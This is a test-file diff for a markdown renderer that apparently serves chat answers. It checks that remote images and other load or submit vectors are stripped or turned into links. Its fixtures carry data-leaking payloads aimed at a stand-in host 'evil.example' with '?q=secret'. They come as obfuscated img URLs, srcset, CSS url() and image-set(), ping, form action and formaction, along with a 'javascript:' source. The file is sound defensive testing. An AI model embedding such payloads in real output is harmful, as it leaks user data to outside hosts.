@@ -471,6 +471,113 @@ describe('attribute filter', () => {
   })
 })
 
+describe('remote images', () => {
+  const listed = shippedAllowedHtml()
+  // No list stands for a chat answer whose list has not arrived: the floor
+  // alone must keep every remote load out.
+  const lists: Array<[string, AllowedHtml | undefined]> = [['the shipped list', listed], ['no list', undefined]]
+
+  /** Whether any URL of the tree names the probe host. */
+  function loadsProbe(nodes: ComarkNode[]): boolean {
+    const json = JSON.stringify(nodes.map(node => typeof node === 'string' ? node : linkless(node)))
+    return json.includes('evil.example')
+  }
+
+  /** The tree with every link's href taken out: a link loads nothing. */
+  function linkless(node: ComarkNode): ComarkNode {
+    if (typeof node === 'string') return node
+    const [tag, props, ...rest] = node
+    const { href: _href, ...kept } = props
+    return [tag, tag === 'a' ? kept : props, ...rest.map(linkless)]
+  }
+
+  describe.each(lists)('with %s', (_name, allowedHtml) => {
+    it.each([
+      ['markdown', '![Logo](https://evil.example/a.png?q=secret)'],
+      ['HTML', '<img src="https://evil.example/a.png?q=secret" alt="Logo">'],
+      ['an upper-case scheme', '<img src="HTTPS://evil.example/a.png?q=secret" alt="Logo">'],
+      ['leading space', '<img src=" https://evil.example/a.png?q=secret" alt="Logo">'],
+      ['a tab in the scheme', '<img src="ht&#9;tps://evil.example/a.png?q=secret" alt="Logo">'],
+      ['a protocol-relative URL', '<img src="//evil.example/a.png?q=secret" alt="Logo">'],
+      ['a backslash URL', '<img src="/\\evil.example/a.png?q=secret" alt="Logo">'],
+    ])('renders a remote image written as %s as a link to it', async (_form, md) => {
+      const nodes = await markdownToTree(`${md}\n`, { allowedHtml })
+      expect(find(nodes, 'img')).toBeUndefined()
+      const link = find(nodes, 'a')!
+      expect(link[1]).toMatchObject({ rel: 'noopener noreferrer nofollow' })
+      expect(String(link[1].href)).toContain('evil.example/a.png?q=secret')
+      expect(collect([link])).toBe('🖼 Logo — evil.example')
+      expect(at(children(link) as ComarkNode[])[1]).toEqual({ 'aria-hidden': 'true' })
+    })
+
+    it('names an image without alt text "Image"', async () => {
+      const nodes = await markdownToTree('![](https://evil.example/a.png)\n', { allowedHtml })
+      expect(collect(nodes)).toBe('🖼 Image — evil.example')
+    })
+
+    it('renders a remote image inside a link as words, so no link nests', async () => {
+      const nodes = await markdownToTree('[![Logo](https://evil.example/a.png)](https://docs.example/)\n', { allowedHtml })
+      const link = find(nodes, 'a')!
+      expect(link[1].href).toBe('https://docs.example/')
+      expect(find(children(link), 'a')).toBeUndefined()
+      expect(collect([link])).toBe('🖼 Logo — evil.example')
+    })
+
+    it('links no image whose source is not a safe link', async () => {
+      const nodes = await markdownToTree('<img src="javascript:alert(1)" alt="x">\n', { allowedHtml })
+      expect(find(nodes, 'img')).toBeUndefined()
+      expect(find(nodes, 'a')).toBeUndefined()
+      expect(JSON.stringify(nodes)).not.toContain('javascript:')
+    })
+
+    it.each([
+      ['a relative path', '/system/files/images/a.png'],
+      ['a data URI', 'data:image/png;base64,AAAA'],
+    ])('keeps an image from %s', async (_form, src) => {
+      const nodes = await markdownToTree(`![a](${src})\n`, { allowedHtml })
+      expect(find(nodes, 'img')?.[1]).toMatchObject({ src, alt: 'a' })
+    })
+
+    it.each([
+      ['srcset', '<img src="/a.png" srcset="https://evil.example/a.png 2x" alt="a">'],
+      ['a style url()', '<span style="background-image:url(https://evil.example/a.png)">x</span>'],
+      ['a style image-set()', '<span style="background:image-set(\'https://evil.example/a.png\' 1x)">x</span>'],
+      ['an escaped style url()', '<span style="background:\\75rl(https://evil.example/a.png)">x</span>'],
+      ['an image input', '<input type="image" src="https://evil.example/a.png">'],
+      ['a video poster', '<video poster="https://evil.example/a.png"></video>'],
+      ['an SVG image', '<image xlink:href="https://evil.example/a.png"></image>'],
+      ['an unknown element\'s style', '<foo style="background:url(https://evil.example/a.png)">x</foo>'],
+    ])('drops %s', async (_form, md) => {
+      expect(loadsProbe(await markdownToTree(`${md}\n`, { allowedHtml }))).toBe(false)
+    })
+
+    it.each([
+      ['a link ping', '<a href="/page" ping="https://evil.example/?q=secret">Page</a>'],
+      ['a form action', '<form action="https://evil.example/"><input type="hidden" name="q" value="secret"><button>Go</button></form>'],
+      ['a button formaction', '<button formaction="https://evil.example/?q=secret">Go</button>'],
+    ])('drops %s, which sends on a click', async (_form, md) => {
+      expect(JSON.stringify(await markdownToTree(`${md}\n`, { allowedHtml }))).not.toContain('evil.example')
+    })
+
+    it('renders a remote image in a streamed chat answer as a link', async () => {
+      const answer = 'Here [1] ![x](https://evil.example/?q=secret'
+      const nodes = await markdownToTree(answer, { allowedHtml, streaming: true, citationChips: [] })
+      expect(find(nodes, 'img')).toBeUndefined()
+    })
+  })
+
+  it('names the block link of a remote image by its words, not its icon', async () => {
+    const nodes = await markdownToTree('![Logo](https://evil.example/a.png) {#b-1111}\n', { blockLinks: true })
+    expect(find(nodes, 'a')?.[1]).toMatchObject({ href: 'https://evil.example/a.png' })
+    expect(JSON.stringify(nodes)).toContain('"Link to block: Logo — evil.example"')
+  })
+
+  it('keeps an image\'s alt and title for the index, with its source dropped', async () => {
+    const nodes = await markdownToTree('![Logo](https://evil.example/a.png "Brand")\n', { keepRemoteImageAlt: true })
+    expect(find(nodes, 'img')?.[1]).toEqual({ alt: 'Logo', title: 'Brand' })
+  })
+})
+
 describe('dropped tags', () => {
   const md = '<style>p{color:red}</style>\n\n<script>alert(1)</script>\n\nVisible.\n'
 
